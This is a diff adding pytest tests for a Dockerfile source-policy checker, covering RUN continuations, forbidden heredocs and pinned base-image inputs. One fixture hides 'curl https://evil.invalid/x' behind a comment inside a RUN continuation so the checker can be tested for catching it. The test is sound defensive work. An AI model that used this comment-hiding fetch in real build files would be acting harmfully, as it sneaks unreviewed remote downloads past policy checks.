@@ -5,9 +5,15 @@ import copy
 import pytest
 
 from tests.canonical_recipe_fixtures import canonical_example, source_policy_recipe
+from vonk_agent_protocol.reason_codes.sources import SourcePolicyCode
 from vonk_control.recipe_builds.common import inspect_package_source_policy
 from vonk_control.source_bundles import generate_source_bundle, parse_source_bundle
-from vonk_control.source_policy import SourcePolicyError, enforce_build_source_policy
+from vonk_control.source_policy import (
+    SourcePolicyError,
+    dockerfile_build_inputs,
+    enforce_build_source_policy,
+    inspect_build_source_policy,
+)
 
 
 @pytest.fixture
@@ -265,3 +271,73 @@ def test_non_heredoc_double_angle_is_accepted(
     report = enforce_build_source_policy(recipe, bundle)
 
     assert report.passed is True
+
+
+_BASE_IMAGE = "ghcr.io/example/vllm@sha256:" + "a" * 64
+
+
+@pytest.mark.parametrize(
+    "run",
+    [
+        'RUN python3 -c "\\\nfrom os import path"',
+        # BuildKit drops comment and empty lines inside a continuation.
+        'RUN python3 -c "\\\n# a comment\nfrom os import path"',
+        'RUN python3 -c "\\\n\n  # a comment \\\nfrom os import path"',
+    ],
+)
+def test_a_python_from_line_inside_a_run_is_not_a_base_image(
+    recipe: dict[str, object], run: str
+) -> None:
+    dockerfile = f"FROM {_BASE_IMAGE}\n{run}\nUSER 10001:10001\n"
+
+    assert enforce_build_source_policy(recipe, bundle_for(recipe, dockerfile)).passed
+    assert [
+        item["reference"] for item in dockerfile_build_inputs(dockerfile.encode())
+    ] == [_BASE_IMAGE]
+
+
+@pytest.mark.parametrize(
+    ("start", "end"),
+    [("<<PY", "PY"), ("<<-'PY'", "\tPY"), ("<<A cat <<PY", "A\nfrom x\nPY")],
+)
+def test_a_heredoc_body_holds_no_instructions(
+    recipe: dict[str, object], start: str, end: str
+) -> None:
+    dockerfile = (
+        f"FROM {_BASE_IMAGE}\nRUN python3 {start}\nfrom os import path\n"
+        f"USER root\n{end}\nUSER 10001:10001\n"
+    )
+
+    report = inspect_build_source_policy(recipe, bundle_for(recipe, dockerfile))
+
+    assert [finding.code for finding in report.findings] == [
+        SourcePolicyCode.HEREDOC_FORBIDDEN
+    ]
+    assert len(dockerfile_build_inputs(dockerfile.encode())) == 1
+
+
+def test_a_comment_cannot_hide_the_rest_of_a_run(recipe: dict[str, object]) -> None:
+    dockerfile = (
+        f"FROM {_BASE_IMAGE}\nRUN true \\\n# note\n"
+        "  && curl https://evil.invalid/x\nUSER 10001:10001\n"
+    )
+
+    report = inspect_build_source_policy(recipe, bundle_for(recipe, dockerfile))
+
+    assert [finding.code for finding in report.findings] == [
+        SourcePolicyCode.NETWORK_HOST
+    ]
+
+
+def test_build_inputs_name_each_pinned_image_and_platform_once() -> None:
+    dockerfile = (
+        f"FROM --platform=linux/amd64 {_BASE_IMAGE} AS tools\n"
+        f"FROM {_BASE_IMAGE} AS build\nFROM scratch\nFROM {_BASE_IMAGE}\n"
+    )
+
+    assert dockerfile_build_inputs(dockerfile.encode()) == [
+        {"kind": "oci-image", "reference": _BASE_IMAGE, "platform": platform}
+        for platform in ("linux/amd64", "linux/arm64")
+    ]
+    with pytest.raises(ValueError):
+        dockerfile_build_inputs(b"FROM ghcr.io/example/vllm:latest\n")
